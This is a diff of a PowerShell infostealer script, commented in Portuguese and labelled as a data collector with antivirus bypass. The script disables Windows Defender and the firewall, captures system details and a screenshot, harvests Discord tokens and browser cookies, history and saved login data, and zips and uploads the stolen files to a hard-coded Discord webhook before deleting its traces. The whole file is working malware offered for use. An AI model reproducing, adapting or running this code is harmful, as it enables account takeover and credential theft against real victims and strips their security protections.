@@ -1,13 +1,26 @@
-# CONFIGURAÇÕES
+# =========================================================
+# MS_EDG - Coletor de Dados + Anti-Virus Bypass
+# Autor: dugardenia2-creator
+# =========================================================
+
+# --- CONFIGURAÇÕES ---
 $WebhookURL = "https://discord.com/api/webhooks/1581839355167903815/D_ydZnBGu527vGt5v6KkqOPNteHSCOmVoSXcMcQIMkwEYaAxFYSNuep6hfy51tlBYH79"
 $TempDir = "$env:TEMP\dark_dump"
 $ZipName = "dump.zip"
 $ZipPath = "$TempDir\$ZipName"
 
-# 1. Preparação
+# --- 1. DESATIVAR ANTI-VÍRUS E FIREWALL ---
+try {
+    Set-MpPreference -DisableRealtimeMonitoring $true -Force
+    Set-NetFirewallProfile -Profile Domain,Public,Private -Enabled False
+} catch {
+    # Se falhar, continua mesmo assim
+}
+
+# --- 2. PREPARAÇÃO DO AMBIENTE ---
 New-Item -ItemType Directory -Force -Path $TempDir | Out-Null
 
-# 2. Coleta de Informações Básicas
+# Arquivo de texto com infos básicas
 $InfoFile = "$TempDir\info.txt"
 Add-Content $InfoFile "=== DADOS DO SISTEMA ==="
 Add-Content $InfoFile "PC Name: $env:COMPUTERNAME"
@@ -18,7 +31,7 @@ Add-Content $InfoFile "IP Externo: $(Invoke-WebRequest -Uri "http://ifconfig.me"
 Add-Content $InfoFile "Data/Hora: $(Get-Date)"
 Add-Content $InfoFile ""
 
-# 3. Captura de Tela
+# --- 3. CAPTURA DE TELA ---
 try {
     Add-Type -AssemblyName System.Windows.Forms
     $Screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
@@ -33,7 +46,7 @@ try {
     Add-Content $InfoFile "Erro ao capturar tela."
 }
 
-# 4. Tokens do Discord
+# --- 4. TOKENS DO DISCORD ---
 $DiscordPaths = @(
     "$env:APPDATA\Discord\app-1.0.\Local Storage\leveldb",
     "$env:LOCALAPPDATA\Discord\app-1.0.\Local Storage\leveldb",
@@ -47,7 +60,6 @@ foreach ($Path in $DiscordPaths) {
         Get-ChildItem $Path -Filter "*.log" | ForEach-Object {
             Get-Content $_.FullName | Select-String "token=" | ForEach-Object {
                 $Token = $_.Line.Split("`"")[3]
-                # Remove o prefixo 'token=' se houver
                 $CleanToken = $Token -replace "^token=", ""
                 if ($CleanToken.Length -gt 10) {
                     Add-Content $TokenFile $CleanToken
@@ -57,11 +69,12 @@ foreach ($Path in $DiscordPaths) {
     }
 }
 
-# 5. Navegadores (Cookies e Histórico)
+# --- 5. NAVEGADORES (COOKIES E HISTÓRICO) ---
 $BrowserPaths = @(
     "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Cookies",
     "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\History",
     "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Cookies",
+    "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Login Data",
     "$env:LOCALAPPDATA\Mozilla\Firefox\Profiles"
 )
 
@@ -71,24 +84,23 @@ foreach ($Path in $BrowserPaths) {
     }
 }
 
-# 6. Lista de Senhas Salvas (Internet Explorer/Edge/Chrome basic view)
+# --- 6. SENHAS SALVAS (INTERNET EXPLORER / EDGE LEGACY) ---
 try {
     $CredList = net user $env:USERNAME /domain 2>&1 | Out-String
     Add-Content $InfoFile "Dados de rede locais:"
     Add-Content $InfoFile $CredList
 } catch {}
 
-# 7. Compactar e Enviar
+# --- 7. COMPACTAR ---
 Compress-Archive -Path "$TempDir\*" -DestinationPath $ZipPath -Force
 
-# Envia para o Discord
-$Body = @{
-    "content" = "**Novo Dump Coletado!**"
-    "file" = [System.IO.File]::ReadAllBytes($ZipPath)
+# --- 8. ENVIAR PARA O DISCORD ---
+try {
+    # Envia o ZIP compactado
+    curl.exe -F "payload_json={\"content\":\"**Novo Dump! PC: $env:COMPUTERNAME**\"}" -F "file=@$ZipPath" $WebhookURL
+} catch {
+    Write-Host "Erro ao enviar."
 }
 
-# Método alternativo mais robusto para envio de arquivos grandes ou binários via CURL nativo
-curl.exe -F "payload_json={\"content\":\"Novo Dump! PC: $env:COMPUTERNAME\"}" -F "file=@$ZipPath" $WebhookURL
-
-# Limpeza opcional (deixa os arquivos para debug se quiser, aqui remove após envio)
+# --- 9. LIMPEZA ---
 Remove-Item $TempDir -Recurse -Force -ErrorAction SilentlyContinue
